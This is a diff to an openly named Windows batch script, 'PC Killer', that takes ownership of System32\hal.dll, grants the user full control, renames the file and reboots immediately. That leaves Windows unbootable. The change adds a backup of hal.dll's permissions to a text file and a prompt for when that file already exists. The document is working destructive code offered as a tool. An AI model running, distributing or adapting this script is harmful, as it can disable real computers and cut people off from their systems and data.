@@ -2,7 +2,7 @@
 title PC Killer
 setlocal
 echo Program Name: PC Killer
-echo Version: 1.4.4
+echo Version: 1.4.5
 echo License: GNU General Public License v3.0
 echo Developer: @YonatanReuvenIsraeli
 echo GitHub: https://github.com/YonatanReuvenIsraeli
@@ -49,13 +49,18 @@ goto "Warning"
 :"CheckKill"
 echo.
 echo Checking if this PC can be killed by this batch file.
-if exist "%windir%\System32\hal.dll" if not exist "%windir%\System32\hal" goto "Kill"
+if exist "%windir%\System32\hal.dll" if not exist "%windir%\System32\hal" goto "KillYes"
 echo This PC cannot be killed by this batch file. Press any key to close this batch file.
 pause > nul 2>&1
 goto "Exit"
 
-:"Kill"
+:"KillYes"
 echo This PC can be killed by this batch file.
+goto "Kill"
+
+:"Kill"
+if exist "%windir%\System32\halPermissions.txt" goto "halPermissionsExist"
+"%windir%\System32\icacls.exe" "%windir%\System32\hal.dll" /save "halPermissions.txt" > nul 2>&1
 "%windir%\System32\takeown.exe" /f "%windir%\System32\hal.dll" > nul 2>&1
 "%windir%\System32\icacls.exe" "%windir%\System32\hal.dll" /grant "%USERNAME%":(f) > nul 2>&1
 ren "%windir%\System32\hal.dll" "hal" > nul 2>&1
@@ -63,6 +68,12 @@ if not "%errorlevel%"=="0" goto "Error"
 endlocal
 "%windir%\System32\shutdown.exe" /r /t 0
 exit
+
+:"halPermissionsExist"
+echo.
+echo Please rename to something else or move to another location "halPermissions.txt" in order for this batch file to proceed. "halPermissions.txt" is not a system file. "halPermissions.txt" is located in the folder "%cd%". Press any key to kill this PC when "halPermissions.txt" is renamed to something else or moved to another location.
+pause > nul 2>&1
+goto "Kill"
 
 :"Error"
 echo.
